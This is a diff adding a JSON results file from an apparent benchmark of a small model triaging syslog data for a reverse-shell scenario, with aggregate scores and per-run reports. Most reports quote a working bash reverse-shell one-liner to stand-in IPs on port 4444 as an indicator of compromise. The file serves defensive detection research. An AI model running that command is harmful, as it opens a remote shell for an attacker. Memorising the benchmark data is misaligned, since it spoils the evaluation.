@@ -1,0 +1,1669 @@
+{
+  "fingerprint": "944c84e3c1c0",
+  "backend": "ollama",
+  "model": "qwen2.5:3b",
+  "mode": "triage",
+  "triage_prompt": "t2",
+  "partial": false,
+  "overview": true,
+  "enrich": true,
+  "strip_comments": true,
+  "overall": {
+    "balanced_accuracy": null,
+    "runs": 16,
+    "malicious_recall": 0.9375,
+    "grounded_recall": 0.9375,
+    "benign_false_alarm_rate": null,
+    "finding_precision": 1.0,
+    "evidence_precision": 1.0,
+    "decoy_lines_cited": 0,
+    "step_coverage": 0.3125,
+    "ioc_recall": 0.703125,
+    "ioc_precision": 1.0,
+    "technique_recall": 0.0,
+    "technique_recall_parent": 0.0
+  },
+  "by_scenario": {
+    "probeb_reverse_shell": {
+      "balanced_accuracy": null,
+      "runs": 16,
+      "malicious_recall": 0.9375,
+      "grounded_recall": 0.9375,
+      "benign_false_alarm_rate": null,
+      "finding_precision": 1.0,
+      "evidence_precision": 1.0,
+      "decoy_lines_cited": 0,
+      "step_coverage": 0.3125,
+      "ioc_recall": 0.703125,
+      "ioc_precision": 1.0,
+      "technique_recall": 0.0,
+      "technique_recall_parent": 0.0,
+      "verdict_correct": 0.9375
+    }
+  },
+  "extras": {
+    "mean_wall_seconds": 12.0,
+    "mean_tool_calls": 0.0,
+    "parse_failures": 0,
+    "invalid_ref_share": 0.0,
+    "ips_not_in_logs": 0,
+    "tool_errors": 0,
+    "recall_with_injection": null,
+    "recall_without_injection": 0.9375,
+    "runs_quoting_injection": 0,
+    "backend_errors": 0,
+    "backend_retries": 0,
+    "duplicate_calls": 0
+  },
+  "runs": [
+    {
+      "run_id": "probeb_reverse_shell-s0",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1698,
+      "generated_tokens": 76,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell via cron job",
+            "evidence": [
+              "syslog:18",
+              "syslog:20",
+              "syslog:21",
+              "syslog:23",
+              "syslog:25",
+              "syslog:27"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "198.51.100.118"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.118/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s1",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "benign",
+      "cited": 0,
+      "cited_gold": 0,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 0,
+      "ioc_gold": 4,
+      "ioc_hit": 0,
+      "ioc_reported": 0,
+      "ioc_reported_ok": 0,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 0,
+      "findings_supported": 0,
+      "rules_fired": [],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 0,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1783,
+      "generated_tokens": 45,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "benign",
+        "threshold": "medium",
+        "findings": []
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s10",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1653,
+      "generated_tokens": 87,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "The cron job runs a reverse shell command to an external IP, which is unauthorized and suspicious.",
+            "evidence": [
+              "syslog:29",
+              "syslog:31",
+              "syslog:32",
+              "syslog:34",
+              "syslog:35",
+              "syslog:37"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "192.0.2.31"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/192.0.2.31/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s11",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1601,
+      "generated_tokens": 74,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command",
+            "evidence": [
+              "syslog:29",
+              "syslog:31",
+              "syslog:32",
+              "syslog:34",
+              "syslog:35",
+              "syslog:37"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "192.0.2.94"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/192.0.2.94/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s12",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1688,
+      "generated_tokens": 82,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "The cron job runs a reverse shell, which is unauthorized and suspicious.",
+            "evidence": [
+              "syslog:32",
+              "syslog:33",
+              "syslog:35",
+              "syslog:36",
+              "syslog:38",
+              "syslog:40"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "203.0.113.72"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/203.0.113.72/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s13",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1688,
+      "generated_tokens": 74,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command",
+            "evidence": [
+              "syslog:16",
+              "syslog:18",
+              "syslog:19",
+              "syslog:21",
+              "syslog:22",
+              "syslog:24"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "203.0.113.3"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/203.0.113.3/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s14",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1554,
+      "generated_tokens": 74,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command",
+            "evidence": [
+              "syslog:17",
+              "syslog:18",
+              "syslog:20",
+              "syslog:21",
+              "syslog:23",
+              "syslog:24"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "203.0.113.89"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/203.0.113.89/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s15",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 4,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 2309,
+      "generated_tokens": 89,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command",
+            "evidence": [
+              "syslog:26",
+              "syslog:27",
+              "syslog:29",
+              "syslog:30",
+              "syslog:32",
+              "syslog:33"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "198.51.100.164"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.164/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s2",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 0.0,
+      "prompt_tokens": 1559,
+      "generated_tokens": 74,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command",
+            "evidence": [
+              "syslog:24",
+              "syslog:26",
+              "syslog:27",
+              "syslog:29",
+              "syslog:30",
+              "syslog:32"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "198.51.100.101"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.101/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s3",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 8.2,
+      "prompt_tokens": 1739,
+      "generated_tokens": 76,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell via cron job",
+            "evidence": [
+              "syslog:12",
+              "syslog:14",
+              "syslog:16",
+              "syslog:18",
+              "syslog:19",
+              "syslog:21"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "192.0.2.88"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/192.0.2.88/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s4",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 30.4,
+      "prompt_tokens": 1650,
+      "generated_tokens": 79,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command which is unauthorized and suspicious",
+            "evidence": [
+              "syslog:34",
+              "syslog:36",
+              "syslog:37",
+              "syslog:40",
+              "syslog:41",
+              "syslog:43"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "192.0.2.78"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/192.0.2.78/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s5",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 28.6,
+      "prompt_tokens": 1563,
+      "generated_tokens": 82,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "The cron job runs a reverse shell command to an external IP address.",
+            "evidence": [
+              "syslog:23",
+              "syslog:24",
+              "syslog:26",
+              "syslog:27",
+              "syslog:29",
+              "syslog:30"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "203.0.113.7"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s6",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 32.8,
+      "prompt_tokens": 1648,
+      "generated_tokens": 74,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command",
+            "evidence": [
+              "syslog:24",
+              "syslog:26",
+              "syslog:27",
+              "syslog:29",
+              "syslog:31",
+              "syslog:33"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "203.0.113.240"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/203.0.113.240/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s7",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 30.7,
+      "prompt_tokens": 1566,
+      "generated_tokens": 86,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "The cron job executes a reverse shell to an external IP, which is unauthorized and suspicious.",
+            "evidence": [
+              "syslog:15",
+              "syslog:17",
+              "syslog:18",
+              "syslog:20",
+              "syslog:21",
+              "syslog:23"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "198.51.100.35"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.35/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s8",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 30.0,
+      "prompt_tokens": 1513,
+      "generated_tokens": 81,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "the cron job runs a reverse shell command to an external IP",
+            "evidence": [
+              "syslog:17",
+              "syslog:19",
+              "syslog:20",
+              "syslog:22",
+              "syslog:23",
+              "syslog:25"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "192.0.2.42"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/192.0.2.42/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    },
+    {
+      "run_id": "probeb_reverse_shell-s9",
+      "scenario": "probeb_reverse_shell",
+      "expected": "malicious",
+      "verdict": "malicious",
+      "cited": 6,
+      "cited_gold": 6,
+      "cited_decoy": 0,
+      "steps": 3,
+      "steps_covered": 1,
+      "ioc_gold": 4,
+      "ioc_hit": 3,
+      "ioc_reported": 2,
+      "ioc_reported_ok": 2,
+      "tech_gold": 3,
+      "tech_hit": 0,
+      "tech_reported": 0,
+      "tech_reported_ok": 0,
+      "tech_gold_parent": 3,
+      "tech_hit_parent": 0,
+      "findings": 1,
